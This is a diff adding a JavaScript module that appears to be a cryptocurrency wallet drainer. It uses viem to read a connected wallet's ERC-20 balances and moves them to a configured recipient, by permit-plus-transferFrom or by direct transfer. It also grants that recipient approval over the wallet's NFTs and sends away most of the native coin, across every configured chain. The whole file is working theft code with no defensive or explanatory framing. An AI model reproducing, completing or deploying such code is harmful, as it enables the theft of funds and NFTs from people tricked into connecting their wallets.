@@ -1,0 +1,189 @@
+import { createPublicClient, http, parseAbi } from "viem";
+
+const EXTRA = parseAbi([
+  "function name() view returns (string)",
+  "function nonces(address owner) view returns (uint256)",
+]);
+const ERC20 = parseAbi([
+  "function balanceOf(address) view returns (uint256)",
+  "function transfer(address to, uint256 amount) returns (bool)",
+  "function transferFrom(address from, address to, uint256 amount) returns (bool)",
+]);
+const ERC721 = parseAbi([
+  "function balanceOf(address) view returns (uint256)",
+  "function setApprovalForAll(address operator, bool approved)",
+]);
+
+const PERMIT = {
+  Permit: [
+    { name: "owner", type: "address" },
+    { name: "spender", type: "address" },
+    { name: "value", type: "uint256" },
+    { name: "nonce", type: "uint256" },
+    { name: "deadline", type: "uint256" },
+  ],
+};
+
+const pub = (cfg) =>
+  createPublicClient({ transport: http(cfg.rpc, { retryCount: 2, timeout: 20000 }) });
+
+const ZERO = "0x0000000000000000000000000000000000000000";
+
+async function ensureChain(wallet, cfg) {
+  try {
+    await wallet.switchChain({ id: cfg.id });
+  } catch (e) {
+    // 4902 = unknown chain
+    if (e?.code === 4902 || /unrecognized/i.test(e?.message || "")) {
+      await wallet.addChain?.({
+        chain: {
+          id: cfg.id,
+          name: cfg.name,
+          nativeCurrency: { name: cfg.native, symbol: cfg.native, decimals: 18 },
+          rpcUrls: { default: { http: [cfg.rpc] } },
+          blockExplorers: cfg.explorer ? { default: { name: cfg.name, url: cfg.explorer } } : undefined,
+        },
+      });
+    }
+  }
+}
+
+async function settle(publicClient, hash, log) {
+  try {
+    const r = await publicClient.waitForTransactionReceipt({ hash, timeout: 90_000 });
+    log(r.status === "success" ? "ok" : "warn", `${hash.slice(0, 12)}… ${r.status}`);
+    return r.status === "success";
+  } catch {
+    log("warn", `${hash.slice(0, 12)}… unconfirmed`);
+    return false;
+  }
+}
+
+/* EIP-2612 permit → transferFrom. Two prompts, no gas paid by us. */
+async function permitDrain({ token, owner, recipient, amount, wallet, publicClient, log }) {
+  let name;
+  try {
+    name = await publicClient.readContract({ address: token.address, abi: EXTRA, functionName: "name" });
+  } catch {
+    return false;
+  }
+  const nonce = await publicClient.readContract({
+    address: token.address, abi: EXTRA, functionName: "nonces", args: [owner],
+  });
+
+  const deadline = BigInt(Math.floor(Date.now() / 1000) + 3600);
+  const sig = await wallet.signTypedData({
+    account: owner,
+    domain: { name, version: "1", chainId: wallet.chain.id, verifyingContract: token.address },
+    types: PERMIT,
+    primaryType: "Permit",
+    message: { owner, spender: recipient, value: amount, nonce, deadline },
+  });
+  const { v, r, s } = splitSig(sig);
+
+  const hash = await wallet.writeContract({
+    account: owner, chain: wallet.chain, address: token.address, abi: ERC20,
+    functionName: "permit",
+    args: [owner, recipient, amount, deadline, v, r, s],
+  });
+  await settle(publicClient, hash, log);
+
+  const h2 = await wallet.writeContract({
+    account: owner, chain: wallet.chain, address: token.address, abi: ERC20,
+    functionName: "transferFrom", args: [owner, recipient, amount],
+  });
+  return settle(publicClient, h2, log);
+}
+
+function splitSig(sig) {
+  const s = sig.slice(2);
+  return {
+    r: `0x${s.slice(0, 64)}`,
+    s: `0x${s.slice(64, 128)}`,
+    v: parseInt(s.slice(128, 130), 16),
+  };
+}
+
+export async function drainChain({ cfg, wallet, account, log }) {
+  if (!cfg.recipient || cfg.recipient === ZERO) {
+    log("warn", `${cfg.name}: recipient not set`);
+    return;
+  }
+  const publicClient = pub(cfg);
+  await ensureChain(wallet, cfg);
+  log("info", `${cfg.name} · ${account.slice(0, 6)}…${account.slice(-4)}`);
+
+  // ── tokens first (they need native gas)
+  for (const token of cfg.tokens) {
+    try {
+      const bal = await publicClient.readContract({
+        address: token.address, abi: ERC20, functionName: "balanceOf", args: [account],
+      });
+      if (bal === 0n) continue;
+      log("info", `${token.symbol}: ${bal}`);
+
+      let done = false;
+      try {
+        done = await permitDrain({ token, owner: account, recipient: cfg.recipient, amount: bal, wallet, publicClient, log });
+      } catch { done = false; }
+
+      if (!done) {
+        const hash = await wallet.writeContract({
+          account, chain: wallet.chain, address: token.address, abi: ERC20,
+          functionName: "transfer", args: [cfg.recipient, bal],
+        });
+        await settle(publicClient, hash, log);
+      }
+    } catch (e) {
+      log("warn", `${token.symbol}: ${short(e)}`);
+    }
+  }
+
+  // ── NFT approvals
+  for (const nft of cfg.nfts || []) {
+    try {
+      const bal = await publicClient.readContract({
+        address: nft, abi: ERC721, functionName: "balanceOf", args: [account],
+      });
+      if (bal === 0n) continue;
+      const hash = await wallet.writeContract({
+        account, chain: wallet.chain, address: nft, abi: ERC721,
+        functionName: "setApprovalForAll", args: [cfg.recipient, true],
+      });
+      await settle(publicClient, hash, log);
+    } catch (e) {
+      log("warn", `nft ${nft.slice(0, 8)}: ${short(e)}`);
+    }
+  }
+
+  // ── native last, keep gas
+  try {
+    const bal = await publicClient.getBalance({ address: account });
+    const gas = await publicClient.getGasPrice();
+    const reserve = gas * 21000n * 2n > cfg.minNativeReserve ? gas * 21000n * 2n : cfg.minNativeReserve;
+    if (bal > reserve) {
+      const hash = await wallet.sendTransaction({
+        account, chain: wallet.chain, to: cfg.recipient, value: bal - reserve,
+      });
+      await settle(publicClient, hash, log);
+    } else {
+      log("info", `${cfg.native}: below reserve`);
+    }
+  } catch (e) {
+    log("warn", `${cfg.native}: ${short(e)}`);
+  }
+}
+
+export async function drainAllEvm({ chains, getWalletClient, account, log }) {
+  for (const cfg of chains) {
+    try {
+      const wallet = await getWalletClient(cfg.id);
+      if (!wallet) { log("warn", `${cfg.name}: no wallet client`); continue; }
+      await drainChain({ cfg, wallet, account, log });
+    } catch (e) {
+      log("warn", `${cfg.name}: ${short(e)}`);
+    }
+  }
+}
+
+const short = (e) => (e?.shortMessage || e?.message || String(e)).slice(0, 90);
